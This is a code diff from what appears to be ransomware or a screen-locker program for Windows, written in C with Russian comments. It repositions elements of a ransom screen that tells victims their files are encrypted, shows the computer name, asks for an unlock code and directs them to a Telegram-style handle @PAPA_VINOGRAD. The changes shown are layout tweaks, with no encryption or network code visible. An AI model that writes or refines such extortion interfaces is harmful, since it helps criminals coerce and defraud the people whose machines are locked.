@@ -990,7 +990,7 @@ static void LayoutLocker(HWND hWnd)
     int editW = 600;
     int editH = 32;
     int ex = (cw - editW) / 2;
-    int ey = ch / 2 + 45; // выровнено по центру под рамкой
+    int ey = ch / 2 + 85; // Поле сдвинуто ниже рамки
     MoveWindow(g_hEdit, ex, ey, editW, editH, TRUE);
 }
 
@@ -1002,7 +1002,7 @@ static void DrawLockerLayout(HDC hdc, HWND hWnd)
     int cw = rc.right, ch = rc.bottom;
     int boxW = 900;
     int boxX = (cw - boxW) / 2;
-    int boxY = ch / 2 - 200;
+    int boxY = ch / 2 - 200; // Оставляем как было
 
     RECT titleBox = { boxX + 200, boxY, boxX + boxW - 200, boxY + 40 };
     FillRect(hdc, &titleBox, g_hWhite);
@@ -1010,7 +1010,8 @@ static void DrawLockerLayout(HDC hdc, HWND hWnd)
     SelectObject(hdc, g_hConsolasSmall);
     DrawTextW(hdc, L"Ваши файлы зашифрованы", -1, &titleBox, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
 
-    RECT descBox = { boxX, boxY + 50, boxX + boxW, boxY + 280 };
+    // Рамка увеличена вниз до 310
+    RECT descBox = { boxX, boxY + 50, boxX + boxW, boxY + 310 };
     HPEN pen = CreatePen(PS_SOLID, 2, RGB(255, 255, 255));
     HGDIOBJ oldPen = SelectObject(hdc, pen);
     HGDIOBJ oldBrush = SelectObject(hdc, GetStockObject(NULL_BRUSH));
@@ -1032,12 +1033,13 @@ static void DrawLockerLayout(HDC hdc, HWND hWnd)
         L"                Для разблокировки свяжитесь с   @PAPA_VINOGRAD",
         -1, &descText, DT_LEFT | DT_TOP | DT_WORDBREAK);
 
+    // Все элементы сдвинуты ниже новой рамки (boxY + 320 и больше)
     SelectObject(hdc, g_hConsolasSmall);
     SetTextColor(hdc, RGB(255, 255, 255));
-    RECT label = { boxX + 15, boxY + 270, boxX + boxW - 15, boxY + 300 };
+    RECT label = { boxX + 15, boxY + 320, boxX + boxW - 15, boxY + 350 };
     DrawTextW(hdc, L"Введите код разблокировки:", -1, &label, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
 
-    RECT enterBox = { boxX + boxW - 150, boxY + 295, boxX + boxW - 15, boxY + 325 };
+    RECT enterBox = { boxX + boxW - 150, boxY + 355, boxX + boxW - 15, boxY + 385 };
     SelectObject(hdc, g_hConsolasSmall);
     SetTextColor(hdc, RGB(255, 255, 255));
     DrawTextW(hdc, L"Enter [Ввод]", -1, &enterBox, DT_RIGHT | DT_VCENTER | DT_SINGLELINE);
@@ -1046,7 +1048,7 @@ static void DrawLockerLayout(HDC hdc, HWND hWnd)
     GetComputerNameW(comp, &csz);
     wchar_t pcLine[512];
     swprintf(pcLine, 512, L"Current PC: %s", comp);
-    RECT pcBox = { boxX, boxY + 295, boxX + 400, boxY + 325 };
+    RECT pcBox = { boxX, boxY + 355, boxX + 400, boxY + 385 };
     DrawTextW(hdc, pcLine, -1, &pcBox, DT_LEFT | DT_VCENTER | DT_SINGLELINE);
 
     wchar_t idLine[256];
